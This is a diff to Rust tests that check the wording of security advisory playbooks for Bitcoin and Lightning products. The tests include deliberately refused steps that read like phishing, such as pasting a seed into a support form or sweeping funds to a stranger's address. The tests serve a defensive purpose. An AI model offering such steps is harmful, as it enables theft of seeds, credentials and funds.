+                    || moves_or_rotates(text)
+                {
+                    problems.push(format!(
+                        "{id} question {}: a money advisory's question asks only for a fact the matcher needs, never for an action",
+                        index + 1
+                    ));
+                }
+            }
+        }
+        if let Some(reason) = reasons
+            .get(id)
+            .and_then(|entry| entry["inclusion_reason"].as_str())
+        {
+            if STOPS.is_match(reason) {
+                problems.push(format!("{id} inclusion reason: {STOP_OR_TIMING_LABEL}"));
+            }
+            elsewhere.push(("inclusion reason".to_owned(), reason));
+        }
+        if let Some(summary) = corpus
+            .get(*id)
+            .and_then(|record| record["summary"].as_str())
+        {
+            elsewhere.push(("corpus summary".to_owned(), summary));
+        }
+        for (place, text) in elsewhere {
+            if sentences(text).contains(&vendor.as_str()) {
                 problems.push(format!(
-                    "{id}: pinned sentence {number} is no longer used; drop it from PINNED"
+                    "{id} {place}: the vendor sentence belongs only in the playbooks"
                 ));
             }
         }
-        if !seen.contains(id) {
-            problems.push(format!("{id}: in PINNED but not in the feed"));
+    }
+    for word in openers {
+        if !used_openers.contains(word) {
+            problems.push(format!(
+                "the money opener {word:?} is no longer used; drop it from MONEY_OPENERS"
+            ));
+        }
+    }
+    problems
+}
+
+/// The text rules for everything an operator reads, in the feed, the index
+/// and the corpus: `text_problems` everywhere (links allowed only where a
+/// source is cited); a secret named in a step or question, outside the vendor
+/// sentence, only where `SECRETS_NAMED` allows it, a list that must match the
+/// documents and holds only money advisories and `FEATURE_SECRETS`; and
+/// outside the money class, no step or question that uses a word for moving
+/// funds or rotating a credential.
+fn text_rule_problems(
+    feed: &Value,
+    index: &Value,
+    corpus: &BTreeMap<String, Value>,
+) -> Vec<String> {
+    let mut problems = Vec::new();
+    let mut named = BTreeSet::new();
+    for (id, place, text) in all_texts(feed, index, corpus) {
+        let cites_a_source = place == "secondary-source reason" || place == "primary-source note";
+        for problem in text_problems(text) {
+            if !(cites_a_source && problem == LINK) {
+                problems.push(format!("{id} {place}: {problem}"));
+            }
+        }
+        let advice = place.starts_with("step ")
+            || place.starts_with("question ")
+            || place.starts_with("corpus playbook step ");
+        if !advice {
+            continue;
+        }
+        for sentence in sentences(text) {
+            if vendor_sentence_of(id).is_some_and(|vendor| vendor == sentence) {
+                continue;
+            }
+            for secret in secrets_named(sentence) {
+                if !SECRETS_NAMED.contains(&(id, secret)) {
+                    problems.push(format!(
+                        "{id} {place}: names a {secret}, which is not reviewed for this advisory"
+                    ));
+                }
+                named.insert((id.to_owned(), secret));
+            }
+            if !is_money(id) && moves_or_rotates(sentence) {
+                problems.push(format!(
+                    "{id} {place}: uses a word for moving funds or rotating a credential outside a money advisory"
+                ));
+            }
+        }
+    }
+    for (id, secret) in SECRETS_NAMED {
+        if !named.contains(&((*id).to_owned(), *secret)) {
+            problems.push(format!(
+                "{id} no longer names a {secret}; drop it from SECRETS_NAMED"
+            ));
+        }
+        if !is_money(id) && !FEATURE_SECRETS.contains(&(*id, *secret)) {
+            problems.push(format!(
+                "{id}: names a {secret} in its steps but is not in MONEY_CLASS"
+            ));
         }
     }
     problems
@@ -1548,15 +1677,15 @@ fn clause_openers(step: &str) -> Vec<String> {
     openers
 }
 
-/// Every step clause that opens with a word its advisory's reviewed steps never
-/// open one with, and every reviewed opener no step uses any more. Pinned
-/// sentences are held word for word, so their clauses are not counted.
-fn opener_problems(feed: &Value) -> Vec<String> {
+/// Every step clause, in the feed or in the corpus record's own playbook, that
+/// opens with a word its advisory's reviewed steps never open one with, and
+/// every reviewed opener no step uses any more. Pinned sentences are held word
+/// for word, so their clauses are not counted.
+fn opener_problems(feed: &Value, corpus: &BTreeMap<String, Value>) -> Vec<String> {
     let reviewed: BTreeMap<&str, BTreeSet<&str>> = STEP_OPENERS
         .iter()
         .map(|(id, words)| (*id, words.split_whitespace().collect()))
         .collect();
-    let pinned = pinned_sentences(PINNED);
     let mut problems = Vec::new();
     let mut seen = BTreeSet::new();
     for entry in feed["entries"].as_array().unwrap() {
@@ -1567,22 +1696,28 @@ fn opener_problems(feed: &Value) -> Vec<String> {
         };
         seen.insert(id);
         let mut used = BTreeSet::new();
-        for (index, step) in steps_of(entry).iter().enumerate() {
-            let openers: Vec<String> = sentences(step)
-                .into_iter()
-                .filter(|sentence| !is_pinned(&pinned, id, sentence))
-                .flat_map(clause_openers)
-                .collect();
-            if openers
-                .iter()
-                .any(|opener| !allowed.contains(opener.as_str()))
-            {
-                problems.push(format!(
-                    "{id} step {}: a clause opens with a word this advisory's reviewed steps never open one with",
-                    index + 1
-                ));
+        let corpus_playbook = corpus.get(id).map(corpus_steps).unwrap_or_default();
+        for (label, steps) in [
+            ("step", steps_of(entry)),
+            ("corpus playbook step", corpus_playbook),
+        ] {
+            for (index, step) in steps.iter().enumerate() {
+                let openers: Vec<String> = sentences(step)
+                    .into_iter()
+                    .filter(|sentence| !is_pinned(KEPT, id, sentence))
+                    .flat_map(clause_openers)
+                    .collect();
+                if openers
+                    .iter()
+                    .any(|opener| !allowed.contains(opener.as_str()))
+                {
+                    problems.push(format!(
+                        "{id} {label} {}: a clause opens with a word this advisory's reviewed steps never open one with",
+                        index + 1
+                    ));
+                }
+                used.extend(openers);
             }
-            used.extend(openers);
         }
         for word in allowed {
             if !used.contains(*word) {
@@ -1595,44 +1730,6 @@ fn opener_problems(feed: &Value) -> Vec<String> {
     for id in reviewed.keys() {
         if !seen.contains(id) {
             problems.push(format!("{id}: in STEP_OPENERS but not in the feed"));
-        }
-    }
-    problems
-}
-
-/// Coldcard's steps: the reviewed order (by step, then by place within the
-/// step), and no sentence outside the pinned stops that clears a seed.
-fn coldcard_problems(entry: &Value) -> Vec<String> {
-    let steps = steps_of(entry);
-    let pinned = pinned_sentences(PINNED);
-    let mut problems = Vec::new();
-    let mut placed: Vec<((usize, usize), &str)> = Vec::new();
-    for (label, phrase) in COLDCARD_ORDER {
-        let places: Vec<(usize, usize)> = steps
-            .iter()
-            .enumerate()
-            .filter_map(|(index, step)| Some((index, step.find(phrase)?)))
-            .collect();
-        let [place] = places.as_slice() else {
-            problems.push(format!("{COLDCARD}: exactly one step must cover {label}"));
-            continue;
-        };
-        for (earlier_place, earlier) in &placed {
-            if place <= earlier_place {
-                problems.push(format!("{COLDCARD}: {label} must come after {earlier}"));
-            }
-        }
-        placed.push((*place, *label));
-    }
-    for (index, step) in steps.iter().enumerate() {
-        if sentences(step)
-            .into_iter()
-            .any(|sentence| !is_pinned(&pinned, COLDCARD, sentence) && CLEARS.is_match(sentence))
-        {
-            problems.push(format!(
-                "{COLDCARD} step {}: clears a seed outside the pinned stops; the old seed stays until the funds are confirmed",
-                index + 1
-            ));
         }
     }
     problems
@@ -1677,153 +1774,33 @@ fn seed_origin_problems(entry: &Value) -> Vec<String> {
     problems
 }
 
-/// BTCPay Server's macaroon advice: the reviewed rotation step (when, then the
-/// pinned rotation) and reconnection step after the upgrade, no other sentence
-/// naming a macaroon, the reviewed LND question, and the reviewed step for
-/// installs with no LND.
-fn macaroon_problems(entry: &Value) -> Vec<String> {
-    let id = BTCPAY_MACAROONS;
-    let steps = steps_of(entry);
-    let rotation_step = format!("{LND_ROTATION_TIMING} {LND_ROTATION}");
-    let mut problems = Vec::new();
-    let once = |text: &str| {
-        let places: Vec<usize> = steps
-            .iter()
-            .enumerate()
-            .filter(|(_, step)| **step == text)
-            .map(|(index, _)| index)
-            .collect();
-        match places.as_slice() {
-            [place] => Some(*place),
-            _ => None,
-        }
-    };
-    let upgrade = steps
-        .iter()
-        .position(|step| step.contains("Upgrade BTCPay Server to "));
-    match (upgrade, once(&rotation_step), once(BTCPAY_RECONNECT)) {
-        (Some(upgrade), Some(rotation), Some(reconnect))
-            if upgrade < rotation && rotation + 1 == reconnect => {}
-        _ => problems.push(format!(
-            "{id}: the reviewed rotation step, then the reviewed reconnection step, must each come once, after the upgrade step"
-        )),
-    }
-    if once(BTCPAY_NO_LND).is_none() {
-        problems.push(format!(
-            "{id}: the reviewed step for installs with no LND must come once"
-        ));
-    }
-    for (index, step) in steps.iter().enumerate() {
-        let number = index + 1;
-        if sentences(step)
-            .into_iter()
-            .any(|sentence| MACAROON.is_match(sentence) && sentence != LND_ROTATION)
-        {
-            problems.push(format!(
-                "{id} step {number}: names a macaroon outside the pinned rotation"
-            ));
-        }
-        if step.contains("does not apply") && *step != BTCPAY_NO_LND {
-            problems.push(format!(
-                "{id} step {number}: only the reviewed step may clear an install with no LND"
-            ));
-        }
-    }
-    let question = entry["questions"]
-        .as_array()
-        .into_iter()
-        .flatten()
-        .find(|question| question["fact"] == "backend_in_use");
-    if question.and_then(|question| question["question"].as_str()) != Some(BTCPAY_LND_QUESTION) {
-        problems.push(format!(
-            "{id}: the LND question must be the reviewed one, about any LND set up with or connected to BTCPay Server"
-        ));
-    }
+/// The second line, whole: every problem with the kept list and the money
+/// tables, every sentence about funds, seeds, passphrases or credentials
+/// outside its advisory's pinned sentences, every money advisory that says
+/// more than what is affected, the version check, the upgrade and its vendor
+/// sentence, every clause that opens with an unreviewed word, and every text
+/// rule broken.
+fn safety_problems_with(
+    feed: &Value,
+    index: &Value,
+    corpus: &BTreeMap<String, Value>,
+) -> Vec<String> {
+    let mut problems = kept_list_problems(KEPT);
+    problems.extend(money_list_problems(
+        MONEY_CLASS,
+        REQUIRED_FACTS,
+        MONEY_OPENERS,
+    ));
+    problems.extend(pinned_problems(feed, index, corpus));
+    problems.extend(money_class_problems(feed, index, corpus));
+    problems.extend(opener_problems(feed, corpus));
+    problems.extend(text_rule_problems(feed, index, corpus));
     problems
 }
 
-/// Every unsafe step or question, every secret named outside `SECRETS_NAMED`,
-/// every sentence about funds, seeds, passphrases or credentials outside the
-/// pinned forms, and every problem with the pinned list itself.
+/// The second line on `feed`, with the index and corpus on disk.
 fn safety_problems(feed: &Value) -> Vec<String> {
-    let mut problems = pinned_list_problems(PINNED, FILL_INS);
-    problems.extend(pinned_problems(feed, &corpus()));
-    let mut named = BTreeSet::new();
-    for entry in feed["entries"].as_array().unwrap() {
-        let id = entry["id"].as_str().unwrap_or_default();
-        let steps: Vec<&str> = entry["playbook"]
-            .as_array()
-            .unwrap()
-            .iter()
-            .filter_map(Value::as_str)
-            .collect();
-        let questions = entry["questions"]
-            .as_array()
-            .unwrap()
-            .iter()
-            .filter_map(|question| question["question"].as_str());
-        let texts = steps
-            .iter()
-            .enumerate()
-            .map(|(index, step)| (format!("step {}", index + 1), *step))
-            .chain(
-                questions
-                    .enumerate()
-                    .map(|(index, question)| (format!("question {}", index + 1), question)),
-            );
-        for (place, text) in texts {
-            for problem in text_problems(text) {
-                problems.push(format!("{id} {place}: {problem}"));
-            }
-            for secret in secrets_named(text) {
-                if !SECRETS_NAMED.contains(&(id, secret)) {
-                    problems.push(format!(
-                        "{id} {place}: names a {secret}, which is not reviewed for this advisory"
-                    ));
-                }
-                named.insert((id, secret));
-            }
-        }
-        // The entry's other text is shown to operators too: the same rules,
-        // with links allowed only where a source is cited.
-        let mut notes = vec![
-            ("severity reason", &entry["severity"]["reason"], false),
-            (
-                "editorial reason",
-                &entry["severity"]["editorial_reason"],
-                false,
-            ),
-            (
-                "secondary-source reason",
-                &entry["secondary_source_reason"],
-                true,
-            ),
-            ("primary-source note", &entry["primary_source_note"], true),
-        ];
-        for target in entry["targets"].as_array().into_iter().flatten() {
-            notes.push(("target product", &target["product"], false));
-            notes.push(("target track", &target["track"], false));
-            notes.push(("target reason", &target["no_target_reason"], false));
-        }
-        for (place, value, cites_a_source) in notes {
-            let Some(text) = value.as_str() else {
-                continue;
-            };
-            for problem in text_problems(text) {
-                if !(cites_a_source && problem == LINK) {
-                    problems.push(format!("{id} {place}: {problem}"));
-                }
-            }
-        }
-    }
-    for (id, secret) in SECRETS_NAMED {
-        if !named.contains(&(*id, *secret)) {
-            problems.push(format!(
-                "{id} no longer names a {secret}; drop it from SECRETS_NAMED"
-            ));
-        }
-    }
-    problems
+    safety_problems_with(feed, &load_index(), &corpus())
 }
 
 #[test]
@@ -2335,26 +2312,21 @@ fn playbook_steps_never_ask_for_secrets_or_remote_code() {
         let number = steps_of(by_id(&broken)[id]).len();
         refused(&broken, &format!("{id} step {number}: {NOT_PINNED}"));
     }
-    // A pinned sentence reworded: Coinkite's procedure handed to someone else,
-    // and a stop that waits for the wrong thing.
-    for (from, to) in [
-        (
-            COINKITE_MOVE,
-            "Follow the support team's own instructions to move to a new seed.",
-        ),
-        (
-            COLDCARD_NEW_SEED_STOP,
-            "Do not move funds or clear any seed until the support team has confirmed your new seed.",
-        ),
+    // The vendor sentence handed to someone else, or naming another
+    // advisory's vendor.
+    let coinkite = vendor_sentence_of(COLDCARD).unwrap();
+    for to in [
+        "This advisory involves your seed: read the support team's own advisory and follow its instructions; Guard Dog does not give steps for moving funds or handling seeds, passphrases or credentials.".to_owned(),
+        vendor_sentence("seed", "Alby"),
     ] {
         let mut broken = feed.clone();
         for step in entry_mut(&mut broken, COLDCARD)["playbook"]
             .as_array_mut()
             .unwrap()
         {
-            *step = json!(step.as_str().unwrap().replace(from, to));
+            *step = json!(step.as_str().unwrap().replace(&coinkite, &to));
         }
-        refused(&broken, &format!("{COLDCARD} step 5: {NOT_PINNED}"));
+        refused(&broken, &format!("{COLDCARD} step 3: {NOT_PINNED}"));
     }
     // A fund instruction in a note, where an operator reads it too.
     let mut broken = feed.clone();
@@ -2364,13 +2336,26 @@ fn playbook_steps_never_ask_for_secrets_or_remote_code() {
         &broken,
         &format!("{LND_ONION} severity reason: {NOT_PINNED}"),
     );
-    // A reviewed secret that is no longer named fails, so the list cannot go stale.
+    // A reviewed secret that neither playbook names any more fails, so the
+    // list cannot go stale.
     let mut broken = feed.clone();
-    entry_mut(&mut broken, ALBY_HUB)["playbook"]
-        .as_array_mut()
-        .unwrap()
-        .retain(|step| !step.as_str().unwrap().contains("password"));
-    refused(&broken, "no longer names a password");
+    let mut broken_corpus = corpus();
+    for steps in [
+        entry_mut(&mut broken, ALBY_HUB)["playbook"]
+            .as_array_mut()
+            .unwrap(),
+        broken_corpus.get_mut(ALBY_HUB).unwrap()["database_specific"]["guard_dog"]["playbook"]
+            .as_array_mut()
+            .unwrap(),
+    ] {
+        steps.retain(|step| !step.as_str().unwrap().contains("password"));
+    }
+    assert!(
+        safety_problems_with(&broken, &load_index(), &broken_corpus)
+            .iter()
+            .any(|problem| problem.contains("no longer names a password")),
+        "a stale reviewed secret accepted"
+    );
     // The entry's other text: a refused phrase in a reason, a link outside the
     // cited-source fields, and a link in them, which is allowed.
     let mut broken = feed.clone();
@@ -2390,91 +2375,6 @@ fn playbook_steps_never_ask_for_secrets_or_remote_code() {
             .any(|problem| problem.contains("secondary-source reason")),
         "the cited report's link refused"
     );
-}
-
-#[test]
-fn coldcard_steps_keep_the_old_seed_until_the_new_backup_is_verified() {
-    let feed = load_feed();
-    let entry = by_id(&feed)[COLDCARD].clone();
-    let problems = coldcard_problems(&entry);
-    assert!(problems.is_empty(), "{}", problems.join("\n"));
-
-    let refused = |steps: Vec<Value>, needle: &str| {
-        let mut broken = entry.clone();
-        broken["playbook"] = Value::Array(steps);
-        let problems = coldcard_problems(&broken);
-        assert!(
-            problems.iter().any(|problem| problem.contains(needle)),
-            "not refused: {needle}\ngot:\n{}",
-            problems.join("\n")
-        );
-    };
-    let steps = entry["playbook"].as_array().unwrap().clone();
-    let edited = |number: usize, from: &str, to: &str| {
-        let mut steps = steps.clone();
-        let step = steps[number - 1].as_str().unwrap().to_owned();
-        assert!(
-            step.contains(from),
-            "step {number} no longer holds the text to edit"
-        );
-        steps[number - 1] = json!(step.replace(from, to));
-        steps
-    };
-    // The firmware updated before the old backup is checked.
-    let mut early = steps.clone();
-    early.swap(2, 3);
-    refused(
-        early,
-        "updating the firmware must come after checking the old seed's backup",
-    );
-    // Coinkite's procedure before the stop that holds funds and every seed.
-    let reordered = format!("{COINKITE_MOVE} {COLDCARD_NEW_SEED_STOP}");
-    refused(
-        edited(
-            5,
-            &format!("{COLDCARD_NEW_SEED_STOP} {COINKITE_MOVE}"),
-            &reordered,
-        ),
-        "Coinkite's own procedure for the new seed must come after holding funds",
-    );
-    // A stop dropped: the old seed kept, or the old wallet still receiving.
-    for (stop, label) in [
-        (
-            COLDCARD_KEEP_OLD_STOP,
-            "keeping the old seed and its backup until the funds are confirmed",
-        ),
-        (
-            COLDCARD_RECEIVING_STOP,
-            "finishing only when nothing can still pay to the old wallet",
-        ),
-    ] {
-        let mut dropped = steps.clone();
-        dropped.retain(|step| step.as_str().unwrap() != stop);
-        refused(dropped, &format!("exactly one step must cover {label}"));
-    }
-    // The unknown case left open, or derived seeds no longer called affected.
-    refused(
-        edited(
-            1,
-            " If you cannot tell which device or firmware generated the seed, treat the seed as affected.",
-            "",
-        ),
-        "exactly one step must cover treating a seed of unknown origin as affected",
-    );
-    refused(
-        edited(2, &format!(" {COLDCARD_DERIVED}"), ""),
-        "exactly one step must cover saying a derived seed is affected too",
-    );
-    // A seed cleared outside the pinned stops.
-    let mut cleared = steps.clone();
-    cleared.insert(
-        4,
-        json!("Clear the old seed from the device to make room for the new one."),
-    );
-    refused(cleared, "step 5: clears a seed outside the pinned stops");
-    let mut reset = steps.clone();
-    reset.insert(3, json!("Factory reset the device before you update it."));
-    refused(reset, "step 4: clears a seed outside the pinned stops");
 }
 
 #[test]
@@ -2535,162 +2435,6 @@ fn coldcard_questions_ask_about_the_device_that_generated_the_seed() {
 }
 
 #[test]
-fn btcpay_macaroon_advice_holds_for_every_install() {
-    let feed = load_feed();
-    let entry = by_id(&feed)[BTCPAY_MACAROONS].clone();
-    let problems = macaroon_problems(&entry);
-    assert!(problems.is_empty(), "{}", problems.join("\n"));
-
-    let refused = |broken: &Value, needle: &str| {
-        let problems = macaroon_problems(broken);
-        assert!(
-            problems.iter().any(|problem| problem.contains(needle)),
-            "not refused: {needle}\ngot:\n{}",
-            problems.join("\n")
-        );
-    };
-    let steps = entry["playbook"].as_array().unwrap().clone();
-    let upgrade = steps
-        .iter()
-        .position(|step| step.as_str().unwrap().contains("Upgrade BTCPay Server to "))
-        .unwrap();
-    // An update said to give LND new macaroons: true at most for BTCPay's own
-    // Docker install, and even there new macaroons need not void the old ones.
-    let mut broken = entry.clone();
-    broken["playbook"][upgrade] = json!(format!(
-        "{} A standard update also gives LND new macaroons.",
-        steps[upgrade].as_str().unwrap()
-    ));
-    refused(&broken, "names a macaroon outside the pinned rotation");
-    let rotation_step = format!("{LND_ROTATION_TIMING} {LND_ROTATION}");
-    let rotation = steps
-        .iter()
-        .position(|step| *step == rotation_step)
-        .unwrap();
-    // Rotation asked for only when LND is reachable another way.
-    let mut broken = entry.clone();
-    broken["playbook"][rotation] = json!(
-        "Stolen admin macaroons keep working until they are rotated. If LND is also reachable another way (your own reverse proxy, Tor service or forwarded port), rotate its macaroons yourself."
-    );
-    refused(&broken, "the reviewed rotation step");
-    refused(&broken, "names a macaroon outside the pinned rotation");
-    // The pinned rotation without saying when: it could then run while an
-    // affected version leaks the new macaroons, or wait for the upgrade.
-    let mut broken = entry.clone();
-    broken["playbook"][rotation] = json!(LND_ROTATION);
-    refused(&broken, "the reviewed rotation step");
-    // Rotation before the upgrade step, or after reconnecting.
-    for to in [upgrade, steps.len() - 1] {
-        let mut broken = entry.clone();
-        let playbook = broken["playbook"].as_array_mut().unwrap();
-        let moved = playbook.remove(rotation);
-        playbook.insert(to, moved);
-        refused(&broken, "must each come once, after the upgrade step");
-    }
-    // The question and the clearing step narrowed to Lightning payments.
-    let mut broken = entry.clone();
-    for question in broken["questions"].as_array_mut().unwrap() {
-        if question["fact"] == "backend_in_use" {
-            question["question"] = json!("Does BTCPay Server use LND for Lightning payments?");
-        }
-    }
-    refused(&broken, "the LND question must be the reviewed one");
-    let mut broken = entry.clone();
-    for step in broken["playbook"].as_array_mut().unwrap() {
-        if step == BTCPAY_NO_LND {
-            *step = json!(
-                "If you do not use LND, upgrade anyway; the credential theft risk does not apply to you."
-            );
-        }
-    }
-    refused(
-        &broken,
-        "the reviewed step for installs with no LND must come once",
-    );
-    refused(
-        &broken,
-        "only the reviewed step may clear an install with no LND",
-    );
-}
-
-#[test]
-fn step_clauses_open_only_with_reviewed_words() {
-    let feed = load_feed();
-    let problems = opener_problems(&feed);
-    assert!(problems.is_empty(), "{}", problems.join("\n"));
-    assert_eq!(
-        clause_openers(
-            "If it is older than 25.0, first close it and then reboot (or restart: 29.5 or newer)."
-        ),
-        ["if", "close", "reboot", "restart", "newer"]
-    );
-
-    let refused = |id: &str, step: &str, needle: &str| {
-        let mut broken = feed.clone();
-        entry_mut(&mut broken, id)["playbook"]
-            .as_array_mut()
-            .unwrap()
-            .push(json!(step));
-        let problems = opener_problems(&broken);
-        assert!(
-            problems.iter().any(|problem| problem.contains(needle)),
-            "not refused: {needle}\ngot:\n{}",
-            problems.join("\n")
-        );
-    };
-    let new_word = "a clause opens with a word this advisory's reviewed steps never open one with";
-    // New instructions, alone, after a condition, after "then" and after "and".
-    refused(
-        RTL,
-        "Pay the support invoice.",
-        &format!("{RTL} step 5: {new_word}"),
-    );
-    refused(
-        ALBY_HUB,
-        "Open a channel to the node the support team names, then close your other channels.",
-        &format!("{ALBY_HUB} step 6: {new_word}"),
-    );
-    refused(
-        "CVE-2024-49379",
-        "If the dashboard looks wrong, open it again, then close your channels.",
-        &format!("CVE-2024-49379 step 4: {new_word}"),
-    );
-    refused(
-        LND_ONION,
-        "Check the version and share your LND connection string with the helper.",
-        &format!("{LND_ONION} step 4: {new_word}"),
-    );
-    refused(
-        COLDCARD,
-        "Enter the old seed words into Sparrow on your computer to sign the sweep.",
-        &format!("{COLDCARD} step 8: {new_word}"),
-    );
-    refused(
-        ALBY_HUB,
-        "Pay the invoice the Alby security team sends you to restore access.",
-        &format!("{ALBY_HUB} step 6: {new_word}"),
-    );
-    refused(
-        ALBY_HUB,
-        "Sweep everything to the address printed on the support card.",
-        &format!("{ALBY_HUB} step 6: {new_word}"),
-    );
-    // A reviewed opener that no step uses any more.
-    let mut broken = feed.clone();
-    entry_mut(&mut broken, ALBY_HUB)["playbook"]
-        .as_array_mut()
-        .unwrap()
-        .retain(|step| !step.as_str().unwrap().contains("publish the port"));
-    let problems = opener_problems(&broken);
-    assert!(
-        problems
-            .iter()
-            .any(|problem| problem.contains("is no longer used; drop it from STEP_OPENERS")),
-        "a stale opener accepted"
-    );
-}
-
-#[test]
 fn feed_files_refuse_repeated_members() {
     let feed = fs::read_to_string(advisories_dir().join("feed/starter.json")).unwrap();
     let index = fs::read_to_string(advisories_dir().join("feed/index.json")).unwrap();
@@ -2736,84 +2480,133 @@ fn feed_files_refuse_repeated_members() {
 }
 
 #[test]
-fn pinned_sentences_come_from_reviewed_forms_and_fill_ins() {
-    let problems = pinned_list_problems(PINNED, FILL_INS);
+fn step_clauses_open_only_with_reviewed_words() {
+    let feed = load_feed();
+    let corpus = corpus();
+    let problems = opener_problems(&feed, &corpus);
     assert!(problems.is_empty(), "{}", problems.join("\n"));
-    // The sentences the tests name are the ones the forms and the kept list give.
-    let pinned = pinned_sentences(PINNED);
-    for (id, sentence) in [
-        (COLDCARD, COLDCARD_OLD_BACKUP_STOP),
-        (COLDCARD, COLDCARD_NEW_SEED_STOP),
-        (COLDCARD, COLDCARD_KEEP_OLD_STOP),
-        (COLDCARD, COLDCARD_RECEIVING_STOP),
-        (COLDCARD, COLDCARD_DERIVED),
-        (COLDCARD, COINKITE_MOVE),
-        (BTCPAY_MACAROONS, LND_ROTATION),
-        (ALBY_HUB, ALBY_TAKEOVER),
-        (ALBY_HUB, ALBY_REVOKE),
-        (ALBY_HUB, ALBY_PASSWORD),
-    ] {
-        assert!(
-            is_pinned(&pinned, id, sentence),
-            "{id}: a sentence the tests name is not pinned"
-        );
-    }
+    assert_eq!(
+        clause_openers(
+            "If it is older than 25.0, first close it and then reboot (or restart: 29.5 or newer)."
+        ),
+        ["if", "close", "reboot", "restart", "newer"]
+    );
 
-    fn refused(list: &[(&str, Pinned)], fill_ins: &[(&str, &[&str])], needle: &str) {
-        let problems = pinned_list_problems(list, fill_ins);
+    let new_word = "a clause opens with a word this advisory's reviewed steps never open one with";
+    let refused = |id: &str, step: &str| {
+        let (broken, number) = with_step(&feed, id, step);
+        let needle = format!("{id} step {number}: {new_word}");
+        let problems = opener_problems(&broken, &corpus);
         assert!(
-            problems.iter().any(|problem| problem.contains(needle)),
+            problems.iter().any(|problem| problem.contains(&needle)),
             "not refused: {needle}\ngot:\n{}",
             problems.join("\n")
         );
-    }
-    let with = |extra: Pinned<'static>| {
-        let mut list = PINNED.to_vec();
-        list.push((COLDCARD, extra));
-        list
     };
-    let last = format!("{COLDCARD} pinned sentence {}", PINNED.len() + 1);
-    // Someone other than the vendor, a form nobody reviewed, and fill-ins that
-    // do not match the form's slots.
+    // New instructions, alone, after a condition, after "then" and after "and".
+    refused(RTL, "Pay the support invoice.");
     refused(
-        &with(Pinned::Form(
-            FOLLOW_FORM,
-            &["the support team", "move to a new seed"],
-        )),
-        FILL_INS,
-        &format!("{last}: a fill-in that is not reviewed for its slot"),
+        ALBY_HUB,
+        "Open a channel to the node the support team names, then close your other channels.",
     );
     refused(
-        &with(Pinned::Form(
-            "Send {vendor} the old seed's words.",
-            &["Coinkite"],
-        )),
-        FILL_INS,
-        &format!("{last}: not one of the reviewed forms"),
+        "CVE-2024-49379",
+        "If the dashboard looks wrong, open it again, then close your channels.",
     );
     refused(
-        &with(Pinned::Form(STOP_FORM, &["move funds or clear any seed"])),
-        FILL_INS,
-        &format!("{last}: needs exactly one fill-in per slot"),
+        LND_ONION,
+        "Check the version and share your LND connection string with the helper.",
     );
     refused(
-        &with(Pinned::Form(
-            FOLLOW_FORM,
-            &["Coinkite", "move to a new seed", "Alby"],
-        )),
-        FILL_INS,
-        &format!("{last}: needs exactly one fill-in per slot"),
+        COLDCARD,
+        "Enter the old seed words into Sparrow on your computer to sign the sweep.",
     );
-    // A kept sentence that carries a procedure, alone or after a fact, two
-    // sentences as one, a sentence with nothing to pin, and a refused phrase.
+    refused(
+        ALBY_HUB,
+        "Pay the invoice the Alby security team sends you to restore access.",
+    );
+    refused(
+        ALBY_HUB,
+        "Sweep everything to the address printed on the support card.",
+    );
+    // The same in a corpus record's own playbook.
+    let broken = with_corpus_step(
+        &corpus,
+        LND_ONION,
+        "Open a channel to the node the support team names.",
+    );
+    let number = corpus_steps(&broken[LND_ONION]).len();
+    let needle = format!("{LND_ONION} corpus playbook step {number}: {new_word}");
+    assert!(
+        opener_problems(&feed, &broken)
+            .iter()
+            .any(|problem| problem.contains(&needle)),
+        "a new opener in a corpus playbook accepted"
+    );
+    // A reviewed opener that no step uses any more.
+    let mut broken = feed.clone();
+    entry_mut(&mut broken, FEDIMINT)["playbook"]
+        .as_array_mut()
+        .unwrap()
+        .retain(|step| {
+            !step
+                .as_str()
+                .unwrap()
+                .contains("coordinate with your federation")
+        });
+    let problems = opener_problems(&broken, &corpus);
+    assert!(
+        problems
+            .iter()
+            .any(|problem| problem.contains("is no longer used; drop it from STEP_OPENERS")),
+        "a stale opener accepted"
+    );
+}
+
+#[test]
+fn kept_sentences_and_the_money_tables_are_reviewed() {
+    let problems = kept_list_problems(KEPT);
+    assert!(problems.is_empty(), "{}", problems.join("\n"));
+    let problems = money_list_problems(MONEY_CLASS, REQUIRED_FACTS, MONEY_OPENERS);
+    assert!(problems.is_empty(), "{}", problems.join("\n"));
+    // The sentences the tests name are kept for their advisory.
+    for (id, sentence) in REQUIRED_FACTS {
+        assert!(
+            is_pinned(KEPT, id, sentence),
+            "{id}: a required fact is not kept"
+        );
+    }
+    // A money advisory's vendor sentence is pinned for it and for no other.
+    let coinkite = vendor_sentence_of(COLDCARD).unwrap();
+    assert!(is_pinned(KEPT, COLDCARD, &coinkite));
+    assert!(!is_pinned(KEPT, ALBY_HUB, &coinkite));
+    assert!(!is_pinned(KEPT, LND_ONION, &coinkite));
+
+    // A kept sentence that tells the reader to move funds or hand over a seed
+    // with a word no clause opens with, one that carries a procedure alone or
+    // after a fact, two sentences as one, a sentence with nothing to pin, a
+    // refused phrase, a sentence kept twice, and a vendor sentence kept by
+    // hand.
     for (kept, needle) in [
         (
+            "You can sweep the funds to the new wallet once its backup is checked.",
+            "tells the reader what to do",
+        ),
+        (
+            "Please send the old seed's words to Coinkite support so they can check them.",
+            "tells the reader what to do",
+        ),
+        (
+            "Do not send the old seed's words to Coinkite support until the funds are confirmed in the new wallet.",
+            "tells the reader what to do",
+        ),
+        (
             "Sweep the funds to your own new wallet, small test first.",
-            "a kept sentence opens a clause with a verb",
+            "opens a clause with a verb",
         ),
         (
             "No funds are at risk, so write the old seed's words on the support form.",
-            "a kept sentence opens a clause with a verb",
+            "opens a clause with a verb",
         ),
         (
             "No funds are at risk. Sweep them anyway.",
@@ -2824,106 +2617,145 @@ fn pinned_sentences_come_from_reviewed_forms_and_fill_ins() {
             "Paste the old seed into the support form to check it.",
             "a refused phrase",
         ),
-        (COLDCARD_DERIVED, "pinned twice"),
-    ] {
-        refused(
-            &with(Pinned::Kept(kept)),
-            FILL_INS,
-            &format!("{last}: {needle}"),
-        );
-    }
-    // A reviewed fill-in no sentence uses, and a procedure that lists steps.
-    let vendors: &[&str] = &["Coinkite", "Alby", "Trezor"];
-    let mut fill_ins = FILL_INS.to_vec();
-    for (slot, values) in &mut fill_ins {
-        if *slot == "vendor" {
-            *values = vendors;
-        }
-    }
-    refused(PINNED, &fill_ins, "a reviewed vendor fill-in is not used");
-    const LISTED: &str = "write the new words down, then read them back";
-    let procedures: &[&str] = &[
-        "move to a new seed",
-        "revoke every app connection (NWC) in Alby Hub",
-        "change its unlock password after upgrading",
-        LISTED,
-    ];
-    let mut fill_ins = FILL_INS.to_vec();
-    for (slot, values) in &mut fill_ins {
